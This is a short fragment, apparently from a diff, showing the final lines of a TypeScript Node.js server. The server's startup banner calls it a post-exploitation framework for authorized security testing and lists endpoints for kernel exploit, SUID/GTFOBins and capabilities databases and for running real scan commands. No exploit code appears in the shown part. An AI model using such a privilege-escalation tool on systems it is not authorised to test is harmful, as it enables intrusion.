+  2712→    res.writeHead(200, { 'Content-Type': 'application/json' });
+  2713→    res.end(JSON.stringify(response));
+  2714→  } catch (error) {
+  2715→    const errorResponse: ApiResponse = {
+  2716→      success: false,
+  2717→      error: error instanceof Error ? error.message : 'Internal server error',
+  2718→      timestamp: new Date()
+  2719→    };
+  2720→    res.writeHead(500, { 'Content-Type': 'application/json' });
+  2721→    res.end(JSON.stringify(errorResponse));
+  2722→  }
+  2723→});
+  2724→
+  2725→const PORT = 3052;
+  2726→
+  2727→server.listen(PORT, () => {
+  2728→  console.log(`╔════════════════════════════════════════════════════════════╗`);
+  2729→  console.log(`║     Production Post-Exploitation Framework v2.0           ║`);
+  2730→  console.log(`║     For Authorized Security Testing Only                ║`);
+  2731→  console.log(`╠════════════════════════════════════════════════════════════╣`);
+  2732→  console.log(`║  Running on port ${PORT}                                    ║`);
+  2733→  console.log(`╠════════════════════════════════════════════════════════════╣`);
+  2734→  console.log(`║  Endpoints:                                              ║`);
+  2735→  console.log(`║  GET  /health                  - Health check             ║`);
+  2736→  console.log(`║  GET  /api/categories           - Get check categories     ║`);
+  2737→  console.log(`║  GET  /api/kernel-exploits      - Kernel exploits DB       ║`);
+  2738→  console.log(`║  GET  /api/suid-database        - GTFOBins/SUID DB         ║`);
+  2739→  console.log(`║  GET  /api/capabilities-database - Capabilities DB          ║`);
+  2740→  console.log(`║  POST /api/scans               - Create scan               ║`);
+  2741→  console.log(`║  POST /api/scans/run           - Run scan (REAL commands) ║`);
+  2742→  console.log(`║  GET  /api/scans/status?scanId=X - Get scan results        ║`);
+  2743→  console.log(`║  GET  /api/scans               - List all scans            ║`);
+  2744→  console.log(`║  DELETE /api/scans            - Delete scan               ║`);
+  2745→  console.log(`╚════════════════════════════════════════════════════════════╝`);
+  2746→});
+  2747→
+  2748→export default server;
+  2749→
